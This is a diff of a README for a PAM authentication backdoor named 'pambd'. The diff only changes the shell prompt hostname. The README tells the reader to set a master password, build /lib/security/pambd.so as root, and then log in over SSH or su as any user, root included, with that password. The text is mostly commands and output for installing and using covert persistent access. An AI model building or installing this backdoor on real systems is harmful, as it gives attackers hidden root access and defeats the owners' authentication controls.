@@ -24,7 +24,7 @@ pambd.c:13:31: fatal error: security/pam_appl.h: No such file or directory
 First install the package **libpam-dev** that contains the needed headers file for compilation:
 
 ```bash
-deftcode pambd $ sudo apt-get install libpam0g-dev
+undetectd pambd $ sudo apt-get install libpam0g-dev
 ```
 
 Now edit the **pambd.c** and set your master custom password:
@@ -37,7 +37,7 @@ After that, generate the pam backdoor with:
 (It needs the root permissions)
 
 ```bash
-deftcode pambd $ sudo sh gen.sh
+undetectd pambd $ sudo sh gen.sh
 ```
 
 This will generate the pam backdoor at **/lib/security/pambd.so**.
@@ -64,29 +64,29 @@ Test the backdoor
 After you have created the pambd backdoor, you can test It.
 
 ```bash
-deftcode pambd $ file /lib/security/pambd.so 
+undetectd pambd $ file /lib/security/pambd.so 
 /lib/security/pambd.so: ELF 64-bit LSB  shared object, x86-64, version 1 (SYSV), dynamically linked, not stripped
 ```
 
 Example with the **SSH** service:
 
 ```bash
-deftcode pambd $ ssh eurialo@deftcode.local
-eurialo@deftcode.local password: 
+undetectd pambd $ ssh eurialo@undetectd.local
+eurialo@undetectd.local password: 
 
 # eg. enter: my_master_passwd or real_user_password
 
 Last login: Thu May 21 05:55:13 2015 from localhost
-deftcode ~ $ 
+undetectd ~ $ 
 ```
 
 Example with **su**:
 
 ```bash
-deftcode pambd $ su -
+undetectd pambd $ su -
 Password: 
 
 # eg. enter: my_master_passwd or real_user_password
 
-deftcode ~ # 
+undetectd ~ # 
 ```
